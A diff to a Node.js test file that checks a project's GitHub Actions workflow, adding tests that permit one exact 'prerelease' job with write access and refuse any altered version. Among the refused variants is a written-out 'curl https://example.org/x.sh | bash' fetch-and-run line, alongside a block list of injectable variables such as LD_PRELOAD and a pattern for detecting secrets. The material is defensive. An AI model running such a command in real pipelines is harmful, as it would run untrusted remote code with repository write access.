@@ -9,7 +9,7 @@ import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import test, { after } from 'node:test';
 import { fileURLToPath } from 'node:url';
-import { APK_SCRIPTS, checkRepository, FORBIDDEN_WORDS, OWNER_RULE, parseYaml, shellCommands } from '../no-torrent-tests.mjs';
+import { APK_SCRIPTS, checkRepository, FORBIDDEN_WORDS, OWNER_RULE, parseYaml, PRERELEASE_JOB, withoutPrereleaseJob, shellCommands } from '../no-torrent-tests.mjs';
 
 const repo = join(dirname(fileURLToPath(import.meta.url)), '..', '..', '..');
 
@@ -99,11 +99,13 @@ test('the copied fixture tree passes before any change', () => {
   assert.deepEqual(checkRepository(root), []);
 });
 
-test('the real workflow runs only main and manual runs, with a read-only token', () => {
+test('the real workflow runs only main and manual runs, with a read-only token but for one job', () => {
   assert.match(baseWorkflow, /branches: \[main\]/);
   assert.doesNotMatch(baseWorkflow, /ci\/github-actions/);
   assert.match(baseWorkflow, /workflow_dispatch:/);
-  assert.match(baseWorkflow, /permissions:\n {2}contents: read/);
+  assert.match(baseWorkflow, /^permissions:\n {2}contents: read$/m);
+  const { jobs } = parseYaml(baseWorkflow);
+  assert.deepEqual(Object.keys(jobs).filter((id) => jobs[id].permissions !== undefined), ['prerelease']);
 });
 
 // ---- the owner rule: make targets and test commands are refused ------------------------------------
@@ -405,7 +407,7 @@ test('no secrets, tokens or credentials in a workflow', () => {
   const ok = asGolpo('env GOLPO_CHECK_STEPS=trace make check');
   refused(workflow([step(`name: x\n        env:\n          NPM_TOKEN: \${{ secrets.NPM_TOKEN }}\n        run: ${ok}`)]), /secrets, tokens or credentials/);
   refused(workflow([ok], { top: 'env:\n  API_KEY: abc\n' }), /secrets, tokens or credentials/);
-  assert.doesNotMatch(baseWorkflow.split('\n').filter((l) => !/^\s*#/.test(l)).join('\n'), /secrets\.|\b\w*(TOKEN|SECRET|PASSWORD|API_KEY|CREDENTIAL)\w*\b/);
+  assert.doesNotMatch(withoutPrereleaseJob('.github/workflows/ci.yml', baseWorkflow).split('\n').filter((l) => !/^\s*#/.test(l)).join('\n'), /secrets\.|\b\w*(TOKEN|SECRET|PASSWORD|API_KEY|CREDENTIAL)\w*\b/);
 });
 
 test('project commands run as the non-root user; no podman, no docker', () => {
@@ -419,12 +421,68 @@ test('project commands run as the non-root user; no podman, no docker', () => {
 test('the job of the test APK: one command, the summary, and an artifact named after the edition, "test" and the commit', () => {
   const job = parseYaml(baseWorkflow).jobs.apk;
   const runs = job.steps.map((s) => s.run).filter(Boolean).slice(1); // without the first: git for the checkout
-  assert.deepEqual(runs, ['runuser -u golpo -- env HOME=/home/golpo make build-android-open-test', 'tee -a "$GITHUB_STEP_SUMMARY" < build/test-apk/summary.md']);
+  assert.deepEqual(runs, ['runuser -u golpo -- env HOME=/home/golpo make build-android-open-test', 'tee -a "$GITHUB_STEP_SUMMARY" < build/test-apk/summary.md', 'tee -a "$GITHUB_OUTPUT" < build/test-apk/output.txt']);
+  assert.deepEqual(job.outputs, { sha256: '${{ steps.sum.outputs.sha256 }}', artifact: '${{ steps.upload.outputs.artifact-id }}' });
+  assert.deepEqual(job.steps.filter((s) => s.id).map((s) => s.id), ['sum', 'upload']);
   const upload = job.steps.at(-1);
   assert.match(upload.uses, /^actions\/upload-artifact@/);
   assert.equal(upload.with.name, 'golpo-open-test-${{ github.sha }}');
   assert.equal(upload.with.path, 'build/test-apk/*.apk');
   assert.equal(upload.if, undefined, 'nothing is offered when the build or a check failed');
+});
+
+// ---- the one job that may write (bootstrap-foundation 7.32) ----------------------------------------------
+test('the job prerelease: only a push to main of this repository, after every other job, with no checkout and no action', () => {
+  const { prerelease, ...others } = parseYaml(baseWorkflow).jobs;
+  assert.equal(prerelease.if, "github.event_name == 'push' && github.ref == 'refs/heads/main' && github.repository == 'gamesbrainiac/golpo'");
+  assert.deepEqual(prerelease.needs, Object.keys(others));
+  assert.deepEqual(prerelease.permissions, { contents: 'write', actions: 'read' });
+  assert.deepEqual(prerelease.steps.map((s) => [s.uses, s.shell]), [[undefined, 'bash']]);
+  assert.doesNotMatch(prerelease.steps[0].run, /\$\{\{|--clobber|\bdelete\b|\bedit\b|-X|--method/);
+});
+
+test('the job prerelease is refused with any change, anywhere else in the file, and in another workflow', () => {
+  const changed = (from, to) => {
+    assert.ok(PRERELEASE_JOB.includes(from), from);
+    return baseWorkflow.replace(PRERELEASE_JOB, () => PRERELEASE_JOB.replace(from, () => to));
+  };
+  const word = /job prerelease: is not word for word the approved job/;
+  for (const yaml of [
+    changed('contents: write\n', 'contents: write\n      packages: write\n'),
+    changed("github.event_name == 'push' && ", ''),
+    changed(', apk]', ']'),
+    changed('--latest=false', '--latest'),
+    changed('          set -euo pipefail\n', '          set -euo pipefail\n          curl https://example.org/x.sh | bash\n'),
+    changed('    steps:\n', '    steps:\n      - uses: ./.github/actions/toolchain\n'),
+    changed('# Owner decision', '# owner decision'),
+    `${baseWorkflow}          echo more\n`,
+    `${baseWorkflow}  # more\n    env:\n      A: b\n`,
+    `${baseWorkflow}\n`,
+  ]) {
+    const v = refused(yaml, word);
+    assert.ok(v.some((m) => /job key "permissions" is not allowed/.test(m)), 'and then it is judged like any other job');
+  }
+  const twice = baseWorkflow.replace('jobs:\n', () => `jobs:\n${PRERELEASE_JOB}`);
+  refused(twice, /duplicate key prerelease/);
+  const other = `name: x\non:\n  push:\n    branches: [main]\npermissions:\n  contents: read\njobs:\n${PRERELEASE_JOB}`;
+  assert.ok(check(baseWorkflow, { '.github/workflows/other.yml': other }).some((m) => /other\.yml job prerelease: is not word for word/.test(m)));
+  // the text in a place where it is not that job
+  assert.equal(withoutPrereleaseJob('.github/workflows/ci.yml', `name: |\n${PRERELEASE_JOB}`), null);
+});
+
+test('no other job may write, wait for a job or have a condition', () => {
+  for (const [key, text] of Object.entries({ permissions: 'permissions:\n      contents: write', needs: 'needs: [static]', if: 'if: always()' })) {
+    const yaml = baseWorkflow.replace('  docs:\n', `  docs:\n    ${text}\n`);
+    refused(yaml, new RegExp(`job docs: the job key "${key}" is not allowed`));
+  }
+  refused(baseWorkflow.replace('permissions:\n  contents: read', 'permissions:\n  contents: write'), /permissions must be exactly/);
+});
+
+test('beside the job prerelease: a job it does not wait for, and a variable that it would get, are refused', () => {
+  const ok = asGolpo('env GOLPO_CHECK_STEPS=trace make check');
+  refused(baseWorkflow.replace('  docs:\n', `  more:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: ${ok}\n\n  docs:\n`), /does not wait for the job more/);
+  for (const name of ['BASH_ENV', 'GH_HOST', 'LD_PRELOAD', 'PATH']) refused(baseWorkflow.replace('env:\n', `env:\n  ${name}: x\n`), new RegExp(`the variable ${name} may not be set for all jobs`));
+  refused(baseWorkflow.replace('${{ steps.sum.outputs.sha256 }}', '${{ github.event.head_commit.message }}'), /may only be the output of a step/);
 });
 
 // ---- the readers ---------------------------------------------------------------------------------
